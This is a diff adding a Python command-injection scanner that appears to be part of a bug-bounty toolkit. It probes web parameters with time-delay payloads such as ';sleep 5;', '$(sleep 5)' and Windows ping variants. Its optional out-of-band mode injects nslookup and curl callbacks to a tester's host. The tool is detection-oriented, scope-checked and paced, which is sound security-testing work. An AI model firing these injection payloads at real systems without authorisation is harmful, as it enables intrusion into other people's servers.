@@ -1,0 +1,95 @@
+#!/usr/bin/env python3
+"""
+cmdi-probe — detect OS command injection safely. Time-based (`sleep N` / Windows `ping -n N 127.0.0.1`) with a
+double confirmation, plus optional out-of-band (DNS lookup of a bin/oob token). Nothing else is executed: no id,
+no file reads, no writes. Through Caido, scope-checked, BB header, paced (bin/hbnet.py).
+
+  cmdi-probe <url-with-params> [...]            GET params
+  cmdi-probe -f urls.txt
+  cmdi-probe --post <url> --data 'host=example.com&x=1'
+  options: --account NAME · --params a,b · --sleep 5 (seconds, 3–10) · --oob (also DNS callbacks; needs bin/oob start)
+           --max N (endpoints, default 50) · --out file (default findings/rce/cmdi.jsonl)
+
+Per param: 2 baselines, then each separator/quote variant with `sleep S` APPENDED to the original value
+(`127.0.0.1;sleep 5`). A variant is a HIT only if: delay ≥ 0.8·S over baseline, AND a re-send with sleep 2·S delays
+≥ 1.6·S (proportional), AND the plain value stays fast. That rules out a slow endpoint.
+With --oob: `;nslookup <token>.<oob>;` style variants; then `bin/oob hits <label>` proves which one fired.
+"""
+import os, sys, json, time, statistics, subprocess, urllib.parse
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+import hbnet
+
+ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+# {S} = seconds. Unix first, then Windows. Each is appended to the param's original value.
+VARIANTS = [(";", ";sleep {S};"), ("|", "|sleep {S}"), ("||", "||sleep {S}||"), ("&&", "&&sleep {S}&&"), ("&", "&sleep {S}&"),
+            ("$()", "$(sleep {S})"), ("backtick", "`sleep {S}`"), ("newline", "\nsleep {S}\n"),
+            ("sq-break", "';sleep {S};'"), ("dq-break", "\";sleep {S};\""), ("sq-subst", "'$(sleep {S})'"),
+            ("win-&", "&ping -n {S1} 127.0.0.1&"), ("win-|", "|ping -n {S1} 127.0.0.1"), ("win-dq", "\"&ping -n {S1} 127.0.0.1&\"")]
+OOBV = [(";", ";nslookup {H};"), ("$()", "$(nslookup {H})"), ("backtick", "`nslookup {H}`"), ("|", "|nslookup {H}"),
+        ("&", "&nslookup {H}&"), ("newline", "\nnslookup {H}\n"), ("curl", ";curl -s http://{H}/;")]
+
+def send(method, url, params, timeout):
+    t = time.time()
+    if method == "GET":
+        u = urllib.parse.urlsplit(url)
+        r = hbnet.request("GET", urllib.parse.urlunsplit((u.scheme, u.netloc, u.path, urllib.parse.urlencode(params), "")), timeout=timeout)
+    else:
+        r = hbnet.request("POST", url, urllib.parse.urlencode(params), timeout=timeout, headers={"Content-Type": "application/x-www-form-urlencoded"})
+    return (time.time() - t), (r[0] if r else None)
+
+def probe_param(method, url, base, p, S, oob, out):
+    orig = base.get(p, "") or "1"
+    params = dict(base)
+    t = [send(method, url, params, 20)[0] for _ in range(2)]
+    b = statistics.median(t)
+    if b > 8: print(f"  skip (baseline {b:.1f}s too slow) {p} {url[:80]}"); return
+    hits = []
+    for name, tpl in VARIANTS:
+        params[p] = orig + tpl.format(S=S, S1=S + 1)
+        d, st = send(method, url, params, S + 20)
+        if d - b < 0.8 * S: continue
+        params[p] = orig; d0, _ = send(method, url, params, 20)                     # still fast without payload?
+        params[p] = orig + tpl.format(S=2 * S, S1=2 * S + 1); d2, _ = send(method, url, params, 2 * S + 20)
+        ok = d2 - b >= 1.6 * S and d0 - b < 0.5 * S
+        print(f"    {'HIT ' if ok else 'noise'} {name}: +{d - b:.1f}s, 2×: +{d2 - b:.1f}s, plain: +{d0 - b:.1f}s")
+        if ok: hits.append({"variant": name, "payload": orig + tpl.format(S=S, S1=S + 1), "delay": round(d - b, 1), "delay_2x": round(d2 - b, 1)}); break
+    oobs = []
+    if oob:
+        for name, tpl in OOBV:
+            lab = f"cmdi-{p}-{name}"[:30]
+            h = subprocess.run([os.path.join(ROOT, "bin", "oob"), "url", lab], capture_output=True, text=True).stdout.strip()
+            if not h or " " in h: print("    oob: not running (bin/oob start) — skipping OOB variants"); break
+            params[p] = orig + tpl.format(H=h); send(method, url, params, 20)
+            oobs.append({"variant": name, "label": lab, "host": h})
+    rec = {"url": url, "method": method, "param": p, "baseline_s": round(b, 2), "status": "HIT" if hits else "none",
+           "hits": hits, "oob_sent": oobs, "account": hbnet.ACCOUNT["name"] if hbnet.ACCOUNT else ""}
+    out.write(json.dumps(rec) + "\n"); out.flush()
+    print(f"  {'HIT (time-based)' if hits else 'no delay':<17} {method} {p:<14} {url[:90]}" + (f"  via {hits[0]['variant']}" if hits else "")
+          + (f"  · {len(oobs)} OOB variants sent → bin/oob hits cmdi-{p}" if oobs else ""))
+
+def main(a):
+    if not a or a[0] in ("-h", "--help"): print(__doc__); return
+    hbnet.need_proxy()
+    opt = lambda k, d=None: a[a.index(k) + 1] if k in a else d
+    if opt("--account"): hbnet.set_account(opt("--account"))
+    S = min(10, max(3, int(opt("--sleep", "5")))); oob = "--oob" in a
+    only = set((opt("--params") or "").split(",")) - {""}
+    mx = int(opt("--max", "50")); outp = opt("--out", os.path.join(ROOT, "findings", "rce", "cmdi.jsonl"))
+    targets = []
+    if "--post" in a: targets.append(("POST", opt("--post"), dict(urllib.parse.parse_qsl(opt("--data", ""), keep_blank_values=True))))
+    urls = [x for x in a if x.startswith("http") and x != opt("--post")]
+    if opt("-f"): urls += [l.strip() for l in open(opt("-f")) if l.strip().startswith("http")]
+    seen = set()
+    for u in urls:
+        s = urllib.parse.urlsplit(u); q = dict(urllib.parse.parse_qsl(s.query, keep_blank_values=True))
+        key = (s.netloc, s.path, tuple(sorted(q)))
+        if q and key not in seen: seen.add(key); targets.append(("GET", urllib.parse.urlunsplit((s.scheme, s.netloc, s.path, "", "")), q))
+    os.makedirs(os.path.dirname(outp), exist_ok=True)
+    with open(outp, "a") as out:
+        for method, url, params in targets[:mx]:
+            if not hbnet.host_ok(urllib.parse.urlsplit(url).hostname): print(f"  DENY {url}"); continue
+            for p in params:
+                if not only or p in only: probe_param(method, url, params, p, S, oob, out)
+    print(f"[cmdi-probe] {min(len(targets), mx)} endpoint(s) -> {outp}", file=sys.stderr)
+
+if __name__ == "__main__": main(sys.argv[1:])
